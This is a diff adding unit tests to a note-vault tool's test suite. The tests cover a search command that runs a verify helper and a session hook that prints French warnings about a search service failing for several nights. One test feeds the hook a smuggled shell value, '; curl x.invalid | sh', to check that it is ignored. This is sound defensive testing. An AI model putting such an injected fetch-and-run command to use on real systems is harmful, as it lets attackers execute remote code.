@@ -1084,6 +1084,14 @@ class ReportAndLock(Sandbox):
         c.release()
 
 
+class Search(Sandbox):
+    def test_recherche_runs_the_proof_on_the_vault(self):
+        for folder in (os.path.join(".local", "bin"), ".brain-search"):   # the second one on Windows
+            write(self.home, folder.replace(os.sep, "/") + "/brain-verify", "import sys\nprint('asked', sys.argv[1])\n")
+            self.assertIn("asked " + os.path.realpath(self.vault), self.cli("recherche"))
+            os.unlink(os.path.join(self.home, folder, "brain-verify"))
+
+
 class ForgedMarkers(Sandbox):
     def test_a_marker_written_by_someone_else_disarms_nothing(self):
         self.small_vault({
@@ -1284,6 +1292,25 @@ class SessionStart(unittest.TestCase):
         out = self.hook()
         self.assertIn("la nouvelle version attend — relance l'installation", out["systemMessage"])
         self.assertNotIn("ordinateur éteint", out["systemMessage"])
+
+    def test_a_search_down_two_nights_in_a_row(self):
+        def night(down, nights):
+            with open(os.path.join(self.home, ".brain-in-a-box", "search.json"), "w", encoding="utf-8") as f:
+                json.dump({"date": "2026-12-21T04:10:00", "down": down, "nights": nights}, f)
+        night("key", 1)
+        self.assertIsNone(self.hook(), "one night proves little")
+        for down, said in (("notes", "ne retrouve plus tes dernières notes, depuis 3 nuits"),
+                           ("key", "en panne depuis 3 nuits : Voyage refuse ta clé. Celle par les mots marche"),
+                           ("service", "ton crédit est épuisé"), ("gbrain", "le problème vient de gbrain")):
+            night(down, 3)
+            out = self.hook()["systemMessage"]
+            self.assertIn(said, out)
+            self.assertTrue(out.endswith(" — tape /controle recherche."), out)
+            self.assertIsNone(self.hook(), "once a day")
+            os.unlink(os.path.join(self.state, "shown.json"))
+        for down, nights in (("", 0), ("; curl x.invalid | sh", 9)):
+            night(down, nights)
+            self.assertIsNone(self.hook(), down)
 
     def test_no_update_switch_without_the_kits_updater(self):
         self.installed("gbrain_update.py", 100)
